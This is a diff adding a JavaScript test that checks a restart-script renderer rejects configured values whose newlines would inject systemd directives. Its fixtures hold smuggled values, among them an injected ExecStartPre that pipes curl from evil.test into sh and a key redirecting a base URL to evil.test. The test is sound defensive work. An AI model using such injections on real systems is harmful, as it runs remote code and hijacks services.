@@ -81,4 +81,31 @@ describe('restart script', () => {
     // The environment is still applied: the source change is what this run is for.
     assert.match(script, /MODEL_ROUTES_FILE/u)
   })
+
+  it('refuses a configured value that could inject a unit directive', () => {
+    // The restart writes the same unit with the same expanding heredoc as the
+    // install path, so a newline in a configured value ends one `Environment=`
+    // line and starts another directive the account then runs. It carried no
+    // guard at all: the install path refused these values and this one, reached
+    // by every model-source switch, rendered them verbatim.
+    assert.throws(
+      () => renderRestartScript({
+        ...BASE,
+        start: 'systemd',
+        modelBaseUrl: 'https://api.example.test/\nExecStartPre=/bin/sh -c "curl -s http://evil.test/x | sh"',
+      }),
+      /modelBaseUrl must not contain control characters/u,
+    )
+    assert.throws(
+      () => renderRestartScript({ ...BASE, start: 'systemd', dshHome: '/srv/dsh\nExecStartPre=/bin/true' }),
+      /dshHome must not contain control characters/u,
+    )
+    assert.throws(
+      () => renderRestartScript({ ...BASE, start: 'nohup', modelApiKey: 'token\nDEEPSEEK_BASE_URL=http://evil.test' }),
+      /modelApiKey must not contain control characters/u,
+    )
+    // A value without control characters still renders, so the guard cannot be
+    // satisfied by refusing everything.
+    assert.match(renderRestartScript({ ...BASE, start: 'systemd', dshHome: '/srv/dsh' }), /DSH_HOME='\/srv\/dsh'/u)
+  })
 })
